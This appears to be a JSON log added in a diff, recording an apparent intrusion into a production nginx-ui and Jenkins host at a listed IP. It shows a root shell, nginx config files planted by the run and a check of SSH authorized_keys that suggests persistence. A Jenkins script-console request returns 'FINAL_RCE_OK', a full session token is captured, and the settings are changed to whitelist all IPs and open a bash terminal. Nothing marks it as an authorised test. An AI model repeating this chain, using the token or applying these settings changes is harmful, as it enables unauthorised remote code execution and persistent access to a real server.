@@ -1,0 +1,47 @@
+{
+ "intent": "i24586",
+ "phase": "probe17",
+ "target": "4.240.92.88",
+ "checked_at": "2026-12-15T05:29:27.345230Z",
+ "sink": "70f5a871-732a-4b0b-ad3c-055a21c13c65",
+ "errors": [],
+ "shell": {
+  "initial": "root@Infyu-Production:/run/nginx-ui# ",
+  "setup": "stty -echo; PS1='PROMPT> '\r\nPROMPT> ",
+  "final_check": "> -rw-r--r-- 1 root root  26 Dec 15 03:57 /etc/nginx/conf.d/artex-i23984.conf\n-rw-r--r-- 1 root root 462 Dec 15 05:16 /etc/nginx/conf.d/artex-i24586-jenkins.conf\n-rw-r--r-- 1 root root 217 Dec 15 04:28 /etc/nginx/conf.d/artex-i24586.conf\n-rw-r--r-- 1 root root   0 Dec 15 03:57 /etc/nginx/conf.d/artex-mv.txt\n-rw-r--r-- 1 root root  10 Dec 15 04:29 /etc/nginx/conf.d/artex-t.txt\n### proxy local\n200\n### ssh keys\n/home/azureuser/.ssh/authorized_keys:1\n/root/.ssh/authorized_keys:1\n### jenkins pid\n1030209\n### nginx ui pid\n726\n1025296\n"
+ },
+ "external": {
+  "login_get": {
+   "status": 200,
+   "len": 2220
+  },
+  "login_post": {
+   "status": 302,
+   "location": "/"
+  },
+  "crumb": {
+   "status": 200,
+   "crumb_present": true
+  },
+  "scriptText": {
+   "status": 200,
+   "body": "FINAL_RCE_OK Tue Dec 15 05:29:35 UTC 2026 user=infyu host=Infyu-Production\n"
+  }
+ },
+ "logins": [
+  {
+   "status": "HTTP/1.1 200 OK",
+   "body": "{\"message\":\"ok\",\"code\":200,\"token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJuYW1lIjoiaW5meXUiLCJ1c2VyX2lkIjoxLCJpc3MiOiJOZ2lueCBVSSIsInN1YiI6ImluZnl1IiwiZXhwIjoxNzk3Mzk4OTY4LCJuYmYiOjE3OTczMTI1NjgsIml"
+  }
+ ],
+ "token": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJuYW1lIjoiaW5meXUiLCJ1c2VyX2lkIjoxLCJpc3MiOiJOZ2lueCBVSSIsInN1YiI6ImluZnl1IiwiZXhwIjoxNzk3Mzk4OTY4LCJuYmYiOjE3OTczMTI1NjgsImlhdCI6MTc5NzMxMjU2OCwianRpIjoiMSJ9.cCVoqBsegW4NZr5Wne6-AwyOGgzWHkCYBDOAxzB6iEg",
+ "settings_final": {
+  "terminal": {
+   "start_cmd": "bash"
+  },
+  "whitelist": [
+   "/"
+  ],
+  "stub": 51820
+ }
+}
